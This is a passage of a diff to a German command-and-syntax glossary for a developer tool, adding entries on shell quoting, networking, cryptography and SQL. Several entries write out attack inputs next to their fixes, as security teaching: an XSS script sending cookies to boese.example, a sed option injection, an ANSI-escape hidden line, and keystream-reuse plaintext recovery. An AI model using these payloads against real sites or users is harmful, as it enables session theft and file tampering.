@@ -1,4 +1,4 @@
-# Glossar von myDE: eingebaute Befehls- und Syntaxübersicht (Bash, Netz, Krypto, SQL, C, HP, Make, gdb).
+# Glossar von myDE: eingebaute Befehls- und Syntaxübersicht (Bash, Netz, Krypto, SQL, C, Hardware, Make, gdb).
 # Jeder Eintrag ist ein [[entry]] mit name, topic, summary, keywords (Suchwörter) und text.
 # Eigene Einträge: glossary.toml im Einstellungsordner im selben Format anlegen.
 
@@ -1073,7 +1073,7 @@ mmv 'von-muster' 'nach-muster'    Muster IMMER quoten (sonst ersetzt die Shell d
   -c           kopieren statt verschieben
 
 Beispiele:
-  mmv "dbs-20251006.*" "dbs-20261016.#1"   Datum im Namen ändern, Endung bleibt
+  mmv "img-20240301.*" "img-20250301.#1"   Datum im Namen ändern, Endung bleibt
   mmv -v '*.JPEG' '#l1.jpg'                FOTO.JPEG -> foto.jpg
   mmv -n '* - *.ogg' '#2 - #1.ogg'         Teile tauschen, erst nur ansehen
 Ohne mmv:  for f in *.jpeg; do mv -- "$f" "${f%.jpeg}.jpg"; done
@@ -1109,14 +1109,14 @@ $var ohne Quotes: an Leerzeichen zerlegt, * ? [ ] werden zu Dateinamen.
   FOO=ls; $FOO               führt ls aus
 Darum immer:  echo "$name"   cp -- "$a" "$b"
 
-Injection (DBS Übung 3):
-  echo "Sei gegrüßt, @@@!" | sed -e s/@@@/$name/
-  Eingabe: x/ -e 1wtest.txt -e s/foo/bar
-  -> sed bekommt 3 Skripte: s/@@@/x/   1wtest.txt   s/foo/bar/
-     1w schreibt Zeile 1 in die Datei test.txt – wer Dateien schreiben kann,
+Injection über eine Option:
+  echo "Willkommen, NAME." | sed -e s/NAME/$name/
+  Eingabe: x/ -e 1wnotiz.txt -e s/a/b
+  -> sed bekommt 3 Skripte: s/NAME/x/   1wnotiz.txt   s/a/b/
+     1w schreibt Zeile 1 in die Datei notiz.txt – wer Dateien schreiben kann,
      kann z. B. Konfigurationen ändern (Admin-Konto anlegen)
 Abhilfe:
-  sed -e "s/@@@/$name/"     ein Argument: sed meldet "Unbekannte Option für »s«"
+  sed -e "s/NAME/$name/"    ein Argument: sed meldet "Unbekannte Option für »s«"
                             (/ & \ in $name wirken aber noch)
   Eingabe prüfen (Whitelist):
     grep -q '^[A-Za-zÄÖÜäöüß]\+$' <<< "$name" || exit 1     (\+: leer geht nicht durch)
@@ -1354,6 +1354,31 @@ nc.traditional -l -p 2345 -c ./skript.sh    Skript bedient die Verbindung (gefä
 Debian: nc ist nc.openbsd (ohne -c/-e); nc.traditional: apt netcat-traditional
 '''
 
+[[entry]]
+name = "ANSI-Escape-Sequenzen (\\e[H\\e[J, ESC M)"
+topic = "Bash"
+summary = "Steuerzeichen fürs Terminal: Bildschirm löschen, Cursor setzen, Farben; versteckte Zeilen sichtbar machen"
+keywords = "ansi escape sequenz sequenzen steuerzeichen esc terminal bildschirm löschen clear cursor farbe versteckt verstecken zeile überschreiben signiert signatur cat -v"
+text = '''
+ESC = Byte 0x1b: in printf/echo -e \e oder \033, in C "\033" (\e geht in gcc auch)
+  \e[H        Cursor nach links oben          \e[5;10H  Cursor in Zeile 5, Spalte 10
+  \e[J        ab Cursor bis Bildschirmende löschen   -> \e[H\e[J = Bildschirm leeren (wie clear)
+  \e[2K       ganze Zeile löschen             \e[1A     Cursor eine Zeile hoch
+  \eM         (ESC M) Reverse Index: Cursor eine Zeile hoch, oben wird zurückgerollt
+  \r          an den Zeilenanfang (nächster Text überschreibt)
+  \e[1;31m    fett rot    \e[32m grün    \e[0m zurücksetzen     \e[?25l / \e[?25h Cursor aus/an
+  printf '\e[H\e[J';  printf ("\033[H\033[J");   in C danach fflush (stdout)
+
+Versteckte Zeile – das Terminal zeigt etwas anderes, als in der Datei steht:
+  printf 'Ich schulde dir 1000 Euro.\n\eM\e[2KIch schulde dir nichts.\n' > brief.txt
+  cat brief.txt   zeigt nur: Ich schulde dir nichts.
+  Eine Signatur (gpg --clearsign) gilt für die BYTES, also auch für die 1000 Euro.
+Sichtbar machen:
+  cat -v brief.txt       ^[M^[[2KIch schulde dir nichts.   (^[ = ESC)
+  hexdump -C brief.txt   … 0a 1b 4d 1b 5b 32 4b …   |...M.[2K|
+  less brief.txt         ESCMESC[2K…   (less -R führt die Sequenzen dagegen aus)
+'''
+
 # ===== Netz =====
 
 [[entry]]
@@ -1441,7 +1466,7 @@ Präfix  Maske              Adressen   Hosts (ohne Netz- und Broadcastadresse)
 Netzadresse = IP & Maske (Hostbits 0);  Broadcast = Hostbits alle 1
 Beispiel 10.1.37.5/20: 37 = 0010 0101, Maske 240 = 1111 0000 -> 32
   Netz 10.1.32.0, Broadcast 10.1.47.255, Hosts 10.1.32.1 – 10.1.47.254
-Beispiel 192.168.192.130/25: Netz 192.168.192.128, Broadcast .255, Hosts .129 – .254
+Beispiel 10.20.30.130/25: Netz 10.20.30.128, Broadcast .255, Hosts .129 – .254
 Gleiches Netz?  (A & Maske) == (B & Maske)
 Nachrechnen: sipcalc 10.1.37.5/20 (apt: sipcalc)
 '''
@@ -1544,13 +1569,13 @@ ssh -R [bind:]rport:ziel:zport user@server
   ich verbinde mich mit ziel:zport (ziel aus MEINER Sicht)
 ssh -D 1080 user@server     SOCKS-Proxy: Programme gehen über den Server ins Netz
 -N  nur Tunnel, kein Befehl     -f  in den Hintergrund
-Beispiel: ssh -L 8631:192.168.65.47:631 user@gw
-  http://localhost:8631 hier = Drucker 192.168.65.47:631, vom gw aus erreicht
-Beispiel: ICH sehe den Drucker 192.168.65.47, Rechner B erreicht nur fw-b:
-  ssh -R 4242:192.168.65.47:631 user@fw-b      B druckt dann über fw-b:4242
-  -R lauscht sonst nur auf 127.0.0.1 von fw-b; für B die Anbindeadresse nennen:
-  ssh -R 192.168.66.1:4242:192.168.65.47:631 user@fw-b
-  (braucht GatewayPorts clientspecified oder yes in sshd_config von fw-b)
+Beispiel: ssh -L 6310:10.8.0.25:631 user@gw
+  http://localhost:6310 hier = Drucker 10.8.0.25:631, vom gw aus erreicht
+Beispiel: ICH sehe den Drucker 10.8.0.25, Rechner B erreicht nur pforte:
+  ssh -R 5000:10.8.0.25:631 user@pforte    B druckt dann über pforte:5000
+  -R lauscht sonst nur auf 127.0.0.1 von pforte; für B die Anbindeadresse nennen:
+  ssh -R 10.9.0.1:5000:10.8.0.25:631 user@pforte
+  (braucht GatewayPorts clientspecified oder yes in sshd_config von pforte)
 Ports unter 1024 nur als root.
 '''
 
@@ -1683,7 +1708,7 @@ Beispiele:
   iptables -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
   iptables -A INPUT -p tcp --dport 22 -s 192.168.1.0/24 -j ACCEPT
   iptables -P INPUT DROP
-  iptables -I FORWARD -i eth0 -o ppp0 --source 192.168.0.197 -j ACCEPT
+  iptables -I FORWARD -i eth1 -o wlan0 --source 10.0.0.42 -j ACCEPT
 alt: -m state --state ESTABLISHED;  Debian 13 setzt es intern in nftables um
 Firewall-Arten: Paketfilter, Stateful (Verbindungszustand), Deep Packet Inspection
   (Inhalt), Proxy (stellvertretend)
@@ -1754,6 +1779,74 @@ ausgepackt (ip route zeigt die Route über tun0).
 Beispiele: WireGuard, OpenVPN, IPsec;  für einen einzelnen Port reicht ssh -L / -R.
 '''
 
+[[entry]]
+name = "lsof -i / Port belegt / kill -HUP"
+topic = "Netz"
+summary = "Welcher Prozess hält einen Port („Address already in use“); Dienst mit SIGHUP die Konfiguration neu lesen lassen"
+keywords = "lsof port belegt besetzt address already in use welcher prozess benutzt fuser ss kill hup sighup konfiguration neu laden reload offene dateien"
+text = '''
+Server startet nicht: "Address already in use" (Errno 98) – ein anderer Prozess lauscht schon.
+Wer?
+  lsof -i :8080                 COMMAND PID USER … TCP *:http-alt (LISTEN)   (apt: lsof)
+  ss -tlnp 'sport = :8080'      … users:(("nc",pid=4735,fd=3))   (als root: alle Prozesse)
+  fuser 8080/tcp                nur die PID   (apt: psmisc);  fuser -k 8080/tcp beendet ihn
+lsof kann mehr: lsof datei (wer hat sie offen), lsof -p PID, lsof -u user, lsof -i tcp
+Ports unter 1024 nur als root.  Gerade beendeter Server: Port kann kurz in TIME_WAIT hängen.
+
+Signale an den Prozess:
+  kill PID          SIGTERM (15): bitte beenden
+  kill -9 PID       SIGKILL: sofort, ohne Aufräumen
+  kill -HUP PID     SIGHUP (1): Dienste (sshd, nginx, …) lesen ihre Konfiguration neu, ohne
+                    Verbindungen abzubrechen; ein Programm ohne Handler wird beendet
+                    (Exit-Status 129 = 128 + 1, in der Shell "Aufgelegt"/"Hangup")
+  Eigenes Skript:  trap 'echo neu laden' HUP
+  HUP heißt "aufgelegt": früher Modem-Verbindung weg; heute Terminal geschlossen.
+  nohup befehl &    läuft weiter, wenn das Terminal zugeht
+'''
+
+[[entry]]
+name = "ssh -X / DISPLAY (X11 weiterleiten)"
+topic = "Netz"
+summary = "Grafische Programme eines anderen Rechners hier anzeigen; DISPLAY-Variable; Risiken"
+keywords = "display x11 x weiterleiten weiterleitung forwarding ssh -x -y fenster grafisch xauth xhost risiko tastatur mitlesen"
+text = '''
+X11: das Programm (Client) schickt seine Fenster an einen X-Server = den Bildschirm.
+DISPLAY sagt, an welchen:  echo $DISPLAY
+  :0                 erster Bildschirm dieses Rechners
+  localhost:10.0     über ssh -X weitergeleitet (sshd lauscht dafür auf Port 6010)
+  rechner:0          direkt übers Netz (TCP 6000) – unverschlüsselt, heute meist abgeschaltet
+ssh -X user@rechner, dann dort: xclock &   -> Fenster erscheint hier
+  ssh setzt DISPLAY und ein Cookie (xauth list) – kein "xhost +" nötig
+  -Y: "vertrauenswürdig", ohne X-Security-Einschränkungen.
+  Debian/Ubuntu: ForwardX11Trusted yes ist Standard (ssh -G rechner | grep -i x11)
+  -> dort ist -X schon wie -Y
+Risiko: Programme auf dem anderen Rechner (auch root dort, oder ein Angreifer, der ihn
+  übernommen hat) dürfen MEINEN Bildschirm benutzen: Tastatur mitlesen (Passwörter),
+  Bildschirm abfotografieren, Tasten einspeisen. Nur zu Rechnern, denen man vertraut.
+xhost + schaltet die Zugriffskontrolle ganz ab: jeder im Netz darf – nie benutzen.
+'''
+
+[[entry]]
+name = "XSS / HTML-Quoting (htmlspecialchars)"
+topic = "Netz"
+summary = "Cross-Site-Scripting: Eingaben ungequotet in HTML -> fremdes JavaScript läuft; & < > \" ' ersetzen"
+keywords = "xss cross site scripting html quoting maskieren escapen htmlspecialchars script einschleusen injection webseite eingabe kommentar &lt; &amp;"
+text = '''
+Eine Seite gibt Benutzereingaben ungeprüft aus (Gästebuch, Suchfeld, Kommentar):
+  Eingabe:  <script>fetch('//boese.example/?c=' + document.cookie)</script>
+  -> läuft im Browser JEDES Besuchers, mit dessen Rechten (Cookies, Sitzung)
+  gespeichert (stored): steht in der Datenbank;  reflektiert: steckt im Link (?q=…)
+Abhilfe: bei der AUSGABE die HTML-Sonderzeichen ersetzen:
+  &  -> &amp;   (zuerst!)    <  -> &lt;    >  -> &gt;    "  -> &quot;    '  -> &#039;
+  PHP:   echo htmlspecialchars ($eingabe);     (PHP 8.1+: auch ' wird ersetzt)
+         <a href="x" title='y'>Tom & Jerry</a>
+      -> &lt;a href=&quot;x&quot; title=&#039;y&#039;&gt;Tom &amp; Jerry&lt;/a&gt;
+  Shell: sed 's/&/\&amp;/g; s/</\&lt;/g; s/>/\&gt;/g; s/"/\&quot;/g'
+Zusätzlich: Cookies mit HttpOnly (JavaScript kommt nicht dran), Content-Security-Policy.
+Nicht verwechseln: SQL-Injection (Datenbank, Abhilfe Prepared Statements),
+  Shell-Injection (siehe Quoting / Injection).
+'''
+
 # ===== Krypto =====
 
 [[entry]]
@@ -1767,8 +1860,8 @@ Symmetrisch: derselbe Schlüssel ver- und entschlüsselt. Schnell.
   Problem: der Schlüsselaustausch
 Asymmetrisch: der öffentliche Schlüssel verschlüsselt (darf jeder haben),
   nur der private entschlüsselt. Langsam. RSA, ElGamal; Diffie-Hellman zum Austausch
-  Idee: einfach durchzuführen, schwer rückgängig zu machen
-  (73 · 97 = 7081 ist leicht, 7081 zu zerlegen schwer)
+  Grundlage: eine Rechnung, die vorwärts billig ist und rückwärts ohne Geheimnis zu teuer
+  (61 · 89 = 5429 ist leicht, 5429 zu zerlegen schwer)
 Hybrid: nur den Schlüssel asymmetrisch austauschen, die Daten symmetrisch
   verschlüsseln (TLS, ssh, gpg)
 Forward Secrecy: je Sitzung ein neuer Schlüssel – ein später gestohlener privater
@@ -1934,6 +2027,137 @@ gpg -c datei                           symmetrisch, nur mit Passwort
 gpg --clearsign -a text.txt            lesbar signieren -> text.txt.asc
 gpg --verify text.txt.asc              Signatur prüfen ("Korrekte Signatur von …")
 gpg -b -a datei                        Signatur als eigene Datei (datei.asc)
+'''
+
+[[entry]]
+name = "Paketquellen vertrauen (deb-Zeile, curl | sh)"
+topic = "Krypto"
+summary = "Wie apt Pakete prüft (signierte Release-Datei, signed-by); warum curl … | sh und trusted=yes gefährlich sind"
+keywords = "paket paketquelle paketquellen vertrauen apt deb zeile sources list signiert signatur schlüssel signed-by trusted curl pipe sh wget installieren fingerprint repository"
+text = '''
+Eine Paketquelle (Debian 13: /etc/apt/sources.list.d/x.sources, alt: eine deb-Zeile):
+  deb [signed-by=/usr/share/keyrings/x.gpg] https://pakete.example.org/debian trixie main
+  oder x.sources, je Feld eine Zeile:
+    Types: deb
+    URIs: https://pakete.example.org/debian
+    Suites: trixie
+    Components: main
+    Signed-By: /usr/share/keyrings/x.gpg
+Prüfkette: InRelease/Release ist mit dem Schlüssel der Quelle signiert -> enthält die
+  Prüfsummen der Paketlisten -> die enthalten die Prüfsummen jeder .deb.
+  Darum reicht sogar http: verändern lässt sich nichts, ohne dass apt es merkt
+  (mitlesen, WAS installiert wird, kann man aber).
+signed-by: dieser Schlüssel gilt NUR für diese Quelle (apt-key gibt es in Debian 13 nicht mehr).
+Den Schlüssel selbst prüfen: Fingerprint mit dem auf einem zweiten Weg (Webseite per
+  https, Handbuch, Kollegin) vergleichen:  gpg --show-keys x.gpg
+Gefährlich:
+  [trusted=yes]          schaltet die Prüfung ab – jeder dazwischen kann Pakete unterschieben
+  curl -fsSL https://… | sh   führt aus, was der Server GERADE liefert: ungelesen, ohne
+                         Signatur, als root mit sudo sh; abgebrochene Übertragung führt eine
+                         halbe Zeile aus. Besser: herunterladen, lesen, Prüfsumme/Signatur
+                         prüfen (sha256sum -c, gpg --verify), dann ausführen.
+Paket von Hand: dpkg -i x.deb prüft keine Signatur.
+Wer die Quelle kontrolliert, bekommt root: jedes Paket hat Skripte, die als root laufen.
+'''
+
+[[entry]]
+name = "Cäsar und Substitution brechen"
+topic = "Krypto"
+summary = "Cäsar: alle 26 Verschiebungen mit tr ausprobieren; Substitution: Buchstabenhäufigkeit zählen"
+keywords = "cäsar caesar brechen knacken entschlüsseln verschiebung substitution monoalphabetisch häufigkeit buchstabenhäufigkeit häufigkeitsanalyse tr brute force"
+text = '''
+Ohne Schlüssel lesen – zwei Wege:
+  (1) jeden möglichen Schlüssel probieren (geht, wenn es wenige gibt)
+  (2) die Statistik der Sprache nutzen (geht, wenn der Text lang genug ist)
+Verschiebung (Cäsar, Schlüssel k = 1 … 25): Weg (1)
+  g="IJW XJJ QNJLY MJZYJ XYNQQ"
+  abc=ABCDEFGHIJKLMNOPQRSTUVWXYZABCDEFGHIJKLMNOPQRSTUVWXYZ
+  for k in {1..25}; do printf '%2d %s\n' "$k" "$(tr A-Z "${abc:26-k:26}" <<< "$g")"; done
+  ->  5 DER SEE LIEGT HEUTE STILL      (Zeile k: jeder Buchstabe k zurück)
+  Abkürzung über (2): der häufigste Geheimbuchstabe steht meist für E;
+    sein Abstand zu E ist k (hier J -> k = 5).  Zurück mit bekanntem k = 5:
+    tr 'A-Za-z' 'V-ZA-Uv-za-u'
+Beliebige Buchstaben-Tabelle (monoalphabetische Substitution): 26! Schlüssel, Weg (1)
+  scheidet aus – aber ein Klartextbuchstabe wird immer zum selben Geheimbuchstaben,
+  also überlebt die Häufigkeit, Weg (2):
+  grep -o '[[:alpha:]]' geheim.txt | tr a-z A-Z | sort | uniq -c | sort -rn | head
+  Deutsch etwa E N I S R A T D H U (E rund 17 %), Englisch E T A O I N.
+  Danach Hypothesen prüfen: doppelte Buchstaben (EE, SS, LL, NN), Wortenden (-EN, -ER),
+  Dreiergruppe SCH, Wörter aus einem oder zwei Buchstaben.
+  Zuordnung Stück für Stück wachsen lassen, Geratenes klein (vom Rest unterscheidbar):
+    von=JQY; nach=elt; tr "$von" "$nach" < geheim.txt     ->  IeW Xee lNeLt MeZte XtNll
+Periodisch wechselnde Verschiebung (Vigenère): Periode bestimmen, dann je Spalte Weg (2).
+'''
+
+[[entry]]
+name = "Stromchiffre: IV / Schlüssel wiederverwendet (XOR)"
+topic = "Krypto"
+summary = "Gleicher Schlüsselstrom zweimal: XOR der Geheimtexte = XOR der Klartexte; ein bekannter Klartext verrät den anderen"
+keywords = "stromchiffre stream cipher iv nonce wiederverwendet wiederverwendung gleicher schlüssel xor geheimtexte klartext one time pad otp ctr rc4 wep keystream"
+text = '''
+Stromchiffre (One-Time-Pad, RC4, AES-CTR, ChaCha20): Schlüsselstrom s aus Schlüssel + IV,
+  c = p XOR s.   Derselbe Schlüssel + IV -> derselbe Strom s.
+Zwei Nachrichten mit demselben s:
+  c1 XOR c2 = (p1 XOR s) XOR (p2 XOR s) = p1 XOR p2      (s fällt heraus)
+  Kennt der Angreifer p1 (Standardtext, Kopfzeile, geratenes Wort): p2 = c1 XOR c2 XOR p1
+  Sonst: wahrscheinliche Wörter an jeder Stelle "hineinschieben" (crib dragging).
+Nachgestellt (Schlüssel und IV absichtlich zweimal gleich):
+  printf 'Treffen um 9 Uhr' | openssl enc -aes-128-ctr -K $K -iv $IV | xxd -p > c1
+  printf 'Passwort ist abc' | openssl enc -aes-128-ctr -K $K -iv $IV | xxd -p > c2
+  python3 -c 'c1=bytes.fromhex(open("c1").read().strip()); c2=bytes.fromhex(open("c2").read().strip())
+  print(bytes(a^b^p for a,b,p in zip(c1,c2,b"Treffen um 9 Uhr")))'
+  -> b'Passwort ist abc'
+Regel: der IV/Nonce darf sich bei gleichem Schlüssel NIE wiederholen (Zähler oder Zufall);
+  er ist nicht geheim und wird mitgeschickt. One-Time-Pad: Schlüssel nur EINMAL.
+Beispiel aus der Praxis: WEP (WLAN) – IV nur 24 Bit, wiederholte sich nach Stunden.
+'''
+
+[[entry]]
+name = "Hybride Verschlüsselung für eine Gruppe"
+topic = "Krypto"
+summary = "Eine Nachricht an viele: Daten einmal mit Sitzungsschlüssel, den Sitzungsschlüssel je Empfänger öffentlich verschlüsselt"
+keywords = "hybrid gruppe gruppe mehrere empfänger viele sitzungsschlüssel session key verteilen gpg -r öffentlicher schlüssel aes rsa mitglied"
+text = '''
+Ziel: n Empfänger, jeder hat ein Schlüsselpaar.
+  1. zufälligen Sitzungsschlüssel k erzeugen (z. B. AES-256)
+  2. Daten EINMAL mit k symmetrisch verschlüsseln: c = AES_k(Daten)
+  3. k für jeden Empfänger i mit dessen öffentlichem Schlüssel verschlüsseln: RSA_pub_i(k)
+  4. senden: c + n kleine Schlüsselpakete
+  Jeder entschlüsselt sein Paket mit dem privaten Schlüssel -> k -> Daten.
+Aufwand: Daten 1-mal statt n-mal verschlüsselt; pro Empfänger nur ein paar hundert Bytes.
+gpg macht genau das:
+  gpg -e -r anna -r ben -r carla brief.txt      -> brief.txt.gpg
+  gpg --list-packets brief.txt.gpg   zeigt je Empfänger ein "pubkey enc packet", dann
+  einmal die verschlüsselten Daten.  Eigenen Schlüssel mit -r dazu, sonst kann man es selbst
+  nicht mehr lesen (oder default-recipient-self in gpg.conf).
+Neues Mitglied: k für es verschlüsseln.  Mitglied raus: NEUES k für alle übrigen –
+  das alte k kennt es ja.
+Rein symmetrisch mit einem gemeinsamen Gruppenschlüssel: jeder kann alles, Austausch schwer,
+  ein Leck betrifft alle.
+'''
+
+[[entry]]
+name = "Web of Trust / Fingerprint prüfen"
+topic = "Krypto"
+summary = "Gehört der öffentliche Schlüssel wirklich der Person? Fingerprint über zweiten Weg, Schlüssel signieren, Vertrauen"
+keywords = "web of trust vertrauen fingerprint fingerabdruck vergleichen schlüssel signieren beglaubigen pgp gpg ca zertifikat pki tofu known_hosts man in the middle"
+text = '''
+Problem: ein öffentlicher Schlüssel "von Anna" kann vom Angreifer sein (Man in the Middle).
+Fingerprint = Hash über den öffentlichen Schlüssel, kurz genug zum Vorlesen:
+  gpg --fingerprint anna        ssh-keygen -lf ~/.ssh/id_ed25519.pub
+  Über einen ZWEITEN Weg vergleichen (persönlich, Telefon mit bekannter Stimme, Visitenkarte),
+  nicht über den Kanal, über den der Schlüssel kam.
+Web of Trust (PGP/gpg): ohne zentrale Stelle
+  gpg --sign-key anna        "ich habe geprüft: dieser Schlüssel gehört Anna" (beglaubigen)
+  gpg --edit-key ben, dann trust   wie sehr ich Ben beim Prüfen ANDERER vertraue
+  Gültig ist Annas Schlüssel, wenn ich ihn selbst signiert habe oder genug Leute, denen ich
+  vertraue (Standard: 1 voll oder 3 teilweise). gpg --check-sigs anna zeigt die Signaturen.
+  Key-Signing-Party: Fingerprints und Ausweise vergleichen, danach signieren.
+PKI (TLS, X.509): Zertifizierungsstellen (CA) signieren; der Browser vertraut ihren
+  Wurzelzertifikaten – hierarchisch statt Netz.
+TOFU (Trust on first use, ssh): beim ersten Mal den Fingerprint bestätigen, er landet in
+  ~/.ssh/known_hosts; ändert er sich später, warnt ssh laut (REMOTE HOST IDENTIFICATION
+  HAS CHANGED).
 '''
 
 # ===== SQL (SQLite und PostgreSQL) =====
@@ -2308,7 +2532,7 @@ keywords = "vereinigung union all zusammenführen untereinander mengen kombinier
 text = '''
 SELECT name FROM studenten
 UNION                     Duplikate entfernt
-SELECT name FROM dozenten;
+SELECT name FROM gaeste;
 
 UNION ALL                 Duplikate bleiben (schneller)
 Beide Teile: gleiche Spaltenanzahl, passende Typen.
@@ -2548,7 +2772,7 @@ PostgreSQL: immer aktiv.
 name = "Autoincrement / SERIAL"
 topic = "SQL"
 summary = "Automatisch hochzählende ID in SQLite und PostgreSQL"
-keywords = "autoincrement automatisch id hochzählen serial identity fortlaufend sequence"
+keywords = "autoincrement automatisch id hochzählen serial identity fortlaufend sequence null falle nextval setval"
 text = '''
 SQLite:
   id INTEGER PRIMARY KEY            vergibt automatisch die nächste ID
@@ -2560,6 +2784,14 @@ PostgreSQL:
 
 Beim INSERT die id einfach weglassen:
   INSERT INTO kunden (name) VALUES ('Anna');
+
+Falle: SQLite nimmt "id SERIAL PRIMARY KEY" ohne Fehler an, zählt aber nicht:
+  jede id bleibt NULL (SERIAL ist dort nur ein Typname; nur INTEGER PRIMARY KEY
+  zählt). Also in SQLite INTEGER PRIMARY KEY, in PostgreSQL SERIAL.
+PostgreSQL: SERIAL = INTEGER NOT NULL DEFAULT nextval('kunden_id_seq').
+  Eigene ids eingefügt -> die Sequenz weiß nichts davon, das nächste INSERT ohne id
+  meldet "duplicate key"; nachziehen:
+  SELECT setval('kunden_id_seq', (SELECT max(id) FROM kunden));
 '''
 
 [[entry]]
@@ -2606,6 +2838,7 @@ SELECT id, name FROM kunden WHERE aktiv = 1;
 SELECT * FROM aktive_kunden;       wie eine Tabelle verwenden
 DROP VIEW IF EXISTS aktive_kunden;
 PostgreSQL: CREATE OR REPLACE VIEW …
+Gespeichertes Ergebnis statt Abfrage: Eintrag "VIEW / MATERIALIZED VIEW".
 '''
 
 [[entry]]
@@ -2626,7 +2859,7 @@ Plan ansehen: EXPLAIN QUERY PLAN SELECT …   (SQLite)
 name = "BEGIN / COMMIT / ROLLBACK"
 topic = "SQL"
 summary = "Transaktionen: mehrere Änderungen ganz oder gar nicht"
-keywords = "transaktion begin commit rollback rückgängig atomar transaction undo"
+keywords = "transaktion begin commit rollback rückgängig atomar transaction undo acid isolation autocommit abgebrochen savepoint"
 text = '''
 BEGIN;                                       (auch BEGIN TRANSACTION;)
 UPDATE konten SET saldo = saldo - 100 WHERE id = 1;
@@ -2636,6 +2869,19 @@ ROLLBACK;                                    statt COMMIT: alles rückgängig
 
 SAVEPOINT sp1; … ROLLBACK TO sp1;            Teil zurücknehmen
 In psql/sqlite3 ohne BEGIN wird jede Anweisung sofort gespeichert.
+
+PostgreSQL: ohne BEGIN ist jede Anweisung eine eigene Transaktion (Autocommit) –
+  auch ein Funktionsaufruf gilt ganz oder gar nicht.
+  Nach einem Fehler im BEGIN-Block ist die Transaktion abgebrochen ("current
+  transaction is aborted"): alles Weitere wird abgelehnt, COMMIT wirkt als ROLLBACK.
+SQLite: nach einem Fehler bleibt der Block offen, frühere Änderungen bleiben drin –
+  selbst ROLLBACK schreiben.
+ACID: atomar (ganz oder gar nicht), konsistent (Regeln gelten danach wieder),
+  isoliert, dauerhaft (nach COMMIT gespeichert, auch bei Absturz).
+Isolation: wie viel gleichzeitige Transaktionen voneinander sehen; PostgreSQL-Standard
+  READ COMMITTED (nur Bestätigtes), strenger:
+  BEGIN ISOLATION LEVEL SERIALIZABLE;
+Vorlage: Kürzel tx
 '''
 
 [[entry]]
@@ -2717,6 +2963,8 @@ Hierarchie (alle Untergebenen von Chef 1):
       FROM mitarbeiter m JOIN unter u ON m.chef_id = u.id
   )
   SELECT * FROM unter;
+
+Kürzester Weg in einem Netz (mit Schutz vor Kreisen): Eintrag "Graph in Tabellen".
 '''
 
 [[entry]]
@@ -2758,6 +3006,446 @@ psql -d datenbank -f datei.sql  Skript ausführen
 \?  \h SELECT  Hilfe
 \q          beenden
 CREATE DATABASE uni;   (in psql, mit Semikolon)
+'''
+
+# Einträge mit runs = ["sqlite"] / ["postgres"] sind ein ganzes Skript (Erklärungen als --
+# Kommentare): ein Test lässt sie mit sqlite3 bzw. psql laufen.
+
+[[entry]]
+name = "Normalformen 1NF 2NF 3NF"
+topic = "SQL"
+summary = "Normalisierung: jede Tatsache nur einmal speichern (1NF, 2NF, 3NF, UNIQUE)"
+keywords = "normalform normalisierung 1nf 2nf 3nf erste zweite dritte redundanz anomalie atomar funktional abhängig transitiv schlüssel zerlegen unique doppelt"
+runs = ["sqlite", "postgres"]
+text = '''
+-- Ziel: jede Tatsache steht genau einmal in der Datenbank.
+-- Redundanz schadet: an einer Stelle geändert, an der anderen vergessen -> Widerspruch
+--   (Änderungsanomalie); letzte Bestellung gelöscht -> Kunde mit weg (Löschanomalie);
+--   Kunde ohne Bestellung nicht speicherbar (Einfügeanomalie).
+--
+-- 1NF: jede Zelle hat genau einen Wert (atomar), keine Liste wie 'Tee, Kaffee'.
+-- 2NF: 1NF, und jede Nicht-Schlüssel-Spalte hängt vom GANZEN Schlüssel ab
+--      (verletzbar nur bei zusammengesetztem Schlüssel).
+-- 3NF: 2NF, und keine Nicht-Schlüssel-Spalte hängt von einer anderen
+--      Nicht-Schlüssel-Spalte ab (keine transitive Abhängigkeit).
+-- Merksatz: "der Schlüssel, der ganze Schlüssel und nichts als der Schlüssel".
+--
+-- Nicht normalisiert: bestellung(nr, datum, kunde, ort, artikel)
+--   1 | 2026-03-02 | Lena | Kassel | Tee, Kaffee   <- Liste in einer Zelle: nicht 1NF
+--   2 | 2026-03-05 | Lena | Kassel | Zucker        <- ort hängt an kunde: nicht 3NF
+-- posten(nr, artikel_id, menge, bezeichnung): bezeichnung hängt nur an artikel_id,
+--   einem Teil des Schlüssels (nr, artikel_id): nicht 2NF.
+-- Normalisiert (zerlegt, über Schlüssel wieder verbunden):
+CREATE TABLE kunde (
+    id   INTEGER PRIMARY KEY,
+    name TEXT NOT NULL,
+    ort  TEXT NOT NULL
+);
+CREATE TABLE artikel (
+    id          INTEGER PRIMARY KEY,
+    bezeichnung TEXT NOT NULL UNIQUE    -- UNIQUE: kein Artikel zweimal
+);
+CREATE TABLE bestellung (
+    nr       INTEGER PRIMARY KEY,
+    datum    DATE NOT NULL,
+    kunde_id INTEGER NOT NULL REFERENCES kunde(id)
+);
+CREATE TABLE posten (                   -- eine Zeile je Artikel statt einer Liste
+    nr         INTEGER REFERENCES bestellung(nr),
+    artikel_id INTEGER REFERENCES artikel(id),
+    menge      INTEGER NOT NULL DEFAULT 1,
+    PRIMARY KEY (nr, artikel_id)
+);
+INSERT INTO kunde VALUES (1, 'Lena', 'Kassel');
+INSERT INTO artikel VALUES (1, 'Tee'), (2, 'Kaffee'), (3, 'Zucker');
+INSERT INTO bestellung VALUES (1, '2026-03-02', 1), (2, '2026-03-05', 1);
+INSERT INTO posten (nr, artikel_id) VALUES (1, 1), (1, 2), (2, 3);
+UPDATE kunde SET ort = 'Fulda' WHERE id = 1;    -- Umzug: genau eine Zeile ändern
+-- Die alte Gesamtsicht entsteht per JOIN (gern als VIEW):
+SELECT b.nr, b.datum, k.name, k.ort, a.bezeichnung
+FROM bestellung b
+JOIN kunde k   ON k.id = b.kunde_id
+JOIN posten p  ON p.nr = b.nr
+JOIN artikel a ON a.id = p.artikel_id
+ORDER BY b.nr, a.bezeichnung;
+'''
+
+[[entry]]
+name = "CREATE FUNCTION (PostgreSQL)"
+topic = "SQL"
+summary = "Eigene Funktion mit LANGUAGE sql oder plpgsql, Beispiel: sichere Überweisung"
+keywords = "function funktion create function plpgsql language sql returns declare begin end raise exception if found überweisung konto geld postgresql dollar quoting"
+runs = ["postgres"]
+text = '''
+-- postgres: bank   (Kopfzeile für Shift+F10; SQLite kennt kein CREATE FUNCTION)
+CREATE TABLE konto (
+    id      INTEGER PRIMARY KEY,
+    inhaber TEXT NOT NULL,
+    saldo   NUMERIC(10,2) NOT NULL
+);
+CREATE TABLE buchung (
+    id     SERIAL PRIMARY KEY,
+    von    INTEGER REFERENCES konto(id),
